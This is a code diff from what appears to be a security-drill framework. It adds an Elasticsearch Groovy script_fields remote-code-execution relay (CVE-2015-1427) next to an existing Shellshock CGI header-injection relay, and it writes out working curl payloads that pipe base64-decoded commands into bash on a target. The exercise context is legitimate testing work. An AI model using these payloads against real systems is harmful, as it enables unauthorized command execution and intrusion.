@@ -68,9 +68,10 @@ PRIVESC_VECTORS = {
     },
 }
 
-# 目标执行通道注册表：exploit_id → 中继形态。仅 shellshock 具备通用 RCE 中继
-# （CGI 头注入可执行任意命令）。sqli 等 SQL 通道无 shell，不得声称为目标执行通道。
-RELAY_CHANNELS = {'csle-shellshock': 'ua-echo'}
+# 目标执行通道注册表：exploit_id → 中继形态。shellshock（CGI 头注入）与 es1427
+# （Groovy script_fields，POST /_search 每请求可执行任意命令）具备通用 RCE 中继。
+# sqli 等 SQL 通道无 shell，不得声称为目标执行通道。
+RELAY_CHANNELS = {'csle-shellshock': 'ua-echo', 'csle-es1427': 'groovy-exec'}
 
 # 工件标记：模板/脚本中 echo __DRILL_ARTIFACT__:<path> 的行会被登记（§六-4）
 ARTIFACT_MARK = '__DRILL_ARTIFACT__:'
@@ -266,6 +267,29 @@ def execute_step(
                     "curl -s -H 'User-Agent: () { :; }; echo Content-Type: text/plain; echo; "
                     "echo %s | base64 -d | bash' http://%s/cgi-bin/vulnerable"
                     % (encoded, channel.get('target_ip', ''))
+                )
+
+        elif relay == 'groovy-exec':
+            _plain = run_command
+
+            def run_command(cmd, timeout=None):  # Groovy script_fields 中继（CVE-2015-1427）
+                # base64 包裹免引号地狱；数组形态 exec 才能携带完整命令
+                # （单串 exec 按空白切词，管道/引号会被截断）。输出在 fields.exp.value[0]，
+                # python3 提取回显（judge 子串判定直接看到命令输出）。
+                encoded = base64.b64encode(cmd.encode()).decode()
+                groovy = (
+                    'java.lang.Math.class.forName("java.lang.Runtime").getRuntime()'
+                    '.exec(["/bin/sh","-c","echo %s | base64 -d | bash"] as String[])'
+                    '.getText()' % encoded
+                )
+                payload = '{"size":1,"script_fields":{"exp":{"script":"%s"}}}' % groovy.replace(
+                    '"', '\\"'
+                )
+                return _plain(
+                    "curl -s -X POST http://%s:9200/_search -H 'Content-Type: application/json' "
+                    "--data-binary '%s' | python3 -c 'import sys,json;"
+                    'd=json.load(sys.stdin);print(d["hits"]["hits"][0]["fields"]["exp"][0])\''
+                    % (channel.get('target_ip', ''), payload)
                 )
 
     # ── 特殊判据钩子 ──
